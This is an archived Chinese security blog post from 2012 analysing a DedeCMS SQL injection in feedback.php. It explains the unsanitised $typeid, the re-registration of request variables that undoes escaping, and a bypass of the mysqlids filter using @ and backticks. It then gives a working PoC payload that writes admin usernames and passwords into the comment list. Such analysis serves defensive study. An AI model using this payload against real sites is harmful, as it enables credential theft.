@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>最近dede注入漏洞分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>最近dede注入漏洞分析</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2012-11-12 10:51:00
+
+<br>
+
+浏览：7754
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">最近dede注入漏洞分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-11-12 10:51:00</span>
+<span class="meta_comments"><a href="articles-21049.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">7754</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个分析是我根据90sec论坛上花若相惜分析的基础上，自己另外分析的，加了一些自己的分析，和他没有细讲的内容，和原文不太一样。<br>
+<br>
+<strong><font size="4">0x01 简述</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;2012年10月30日一个名为cyg07的白帽子向乌云提交了这个注入漏洞。可以导致注入的原因是$typeid变量没有做任何校验，便插入进了SQL语句，导致攻击者可以将查询内容插入进评论位置。<br>
+Dedecms所有版本均受影响，官方已经发布了针对这个漏洞的补丁。漏洞在乌云报告地址为<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-014076" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-014076</a>。<br>
+<strong><font size="4">0x02 分析</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;漏洞出现在plus\feedback.php文件中，关键代码如下：<div id="code0"><pre><code class="php">...<br>
+if($comtype == 'comments')<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$arctitle = addslashes($title);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($msg!='')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{//$typeid变量未做初始化<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$inquery = "INSERT INTO `#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`, `mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; VALUES ('$aid','$typeid','$username','$arctitle','$ip','$ischeck','$dtime', '{$cfg_ml-&gt;M_ID}','0','0','$feedbacktype','$face','$msg'); ";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; echo $inquery;//调试，输出查询语句<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$rs = $dsql-&gt;ExecuteNoneQuery($inquery);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(!$rs)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ShowMsg(' 发表评论错误! ', '-1');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //echo $dsql-&gt;GetError();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+…<br>
+}</code></pre></div>$typeid为用户可控变量，且在插入SQL语句前未进行任何校验，导致攻击者可以将自己构建的SQL语句插入到原有语句中。但是在文件开头包含如下内容：<div id="code1"><pre><code class="php">require_once(dirname(__FILE__)."/../include/common.inc.php");<br>
+if($cfg_feedback_forbid=='Y') exit('系统已经禁止评论功能！');<br>
+require_once(DEDEINC."/filter.inc.php");</code></pre></div>在common.inc.php中会对所有request内容进行转义，代码如下：<div id="code2"><pre><code class="php">function _RunMagicQuotes(&amp;$svar)<br>
+{<br>
+&nbsp; &nbsp; if(!get_magic_quotes_gpc())<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if( is_array($svar) )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;foreach($svar as $_k =&gt; $_v) $svar[$_k] = _RunMagicQuotes($_v);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if( strlen($svar)&gt;0 &amp;&amp; preg_match('#^(cfg_|GLOBALS|_GET|_POST|_COOKIE)#',$svar) )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit('Request var not allow!');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$svar = addslashes($svar);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $svar;<br>
+}<br>
+…..<br>
+foreach(Array('_GET','_POST','_COOKIE') as $_request)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach($$_request as $_k =&gt; $_v) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if($_k == 'nvarname') ${$_k} = $_v;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;else ${$_k} = _RunMagicQuotes($_v);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; }<br>
+….</code></pre></div>但是在后面的filter.inc.php文件中有如下代码：<div id="code3"><pre><code class="php">function _FilterAll($fk, &amp;$svar)<br>
+{<br>
+&nbsp; &nbsp; global $cfg_notallowstr,$cfg_replacestr;<br>
+&nbsp; &nbsp; if( is_array($svar) )<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach($svar as $_k =&gt; $_v)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$svar[$_k] = _FilterAll($fk,$_v);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; else<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($cfg_notallowstr!='' &amp;&amp; preg_match("#".$cfg_notallowstr."#i", $svar))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ShowMsg(" $fk has not allow words!",'-1');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;exit();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($cfg_replacestr!='')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$svar = preg_replace('/'.$cfg_replacestr.'/i', "***", $svar);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $svar;<br>
+}<br>
+<br>
+/* 对_GET,_POST,_COOKIE进行过滤 */<br>
+[color=Red]foreach(Array('_GET','_POST','_COOKIE') as $_request)<br>
+{<br>
+&nbsp; &nbsp; foreach($$_request as $_k =&gt; $_v)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;${$_k} = _FilterAll($_k,$_v);<br>
+&nbsp; &nbsp; }<br>
+}[/color]</code></pre></div>这段代码的目的是为了过滤一些敏感名词，但是在红色代码段对GET，POST，COOKIE变量进行了重新注册，导致绕过了之前的转义过滤。提交带有typeid=1’的数据包到feedback.php，将SQL语句打印出来，效果如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/12111210466a4d5a4c5a8630a4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/12111210466a4d5a4c5a8630a4.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;所以在这个页面攻击者可以提交带有单引号的语句来对原有SQL语句进行封闭，但是由于dedecms封装了80sec开发的mysqlids，校验SQL语句中的内容。判断SQL语句中是否存在union，sleep，load_file，子查询等攻击者可能会用到的SQL语句。下面来看下mysqlids校验文件的代码片段：<div id="code4"><pre><code class="php">while (TRUE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$pos = strpos($db_string, '\'', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($pos === FALSE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$clean .= substr($db_string, $old_pos, $pos - $old_pos);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while (TRUE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos1 = strpos($db_string, '\'', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos2 = strpos($db_string, '\\', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($pos1 === FALSE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; elseif ($pos2 == FALSE || $pos2 &gt; $pos1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$pos = $pos1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos = $pos2 + 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$clean .= '$s$';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$old_pos = $pos + 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$clean .= substr($db_string, $old_pos);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$clean = trim(strtolower(preg_replace(array('~\s+~s' ), array(' '), $clean)));</code></pre></div>这段代码中将SQL语句中，单引号中所包含的内容视为可信的，用$s$代替，然后会在后面校验重新组合的SQL语句，查看其中是否有非法的查询语句。但是在校验内容中，未过滤mysql的定义用户变量的关键字@和关键字封闭字符“`”（反引号）。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;这将导致攻击者可以通过这个方法在不引起mysql语法错误的情况下，构造两个单引号，这两个带引号之间的内容为恶意的SQL语句，凭此来绕过mysqlids的检测。<br>
+0x03 验证<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;这个漏洞的能够实现利用的前提是GPC关闭，利用PoC如下：<div id="code5"><pre><code class="php">typeid=123′,@`’`,0×11111,1111,1,1351739660, 0,0,0,0,0,(SELECT concat(uname,0x5f,pwd,0x5f) FROM `#@__admin`)),(1,’1111</code></pre></div>这段PoC插入到提交表单中，提交到目标的SQL语句就变成了：<div id="code6"><pre><code class="php">INSERT INTO `#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`, `mid`,`bad`,`good`,`ftype`,`face`,`msg`) VALUES ('1','123’,@`’`,0x11111,1111,1,1351739660, 0,0,0,0,0,(SELECT concat(uname,0x5f,pwd,0x5f) FROM `#@__admin`)),(1,’1111','游客','paxmac','127.0.0.1','1','1351774092', '0','0','0','feedback','0','sss');</code></pre></div>原SQL语句多了一条插入内容，msg字段的内容变为dede数据库中管理员表的用户名和密码。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;实施效果如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/1211121049dc7554f0ac7782cc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/1211121049dc7554f0ac7782cc.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/12111210505669511effd32f5d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/12111210505669511effd32f5d.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;管理员的用户名和密码都插入到了评论列表中了。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
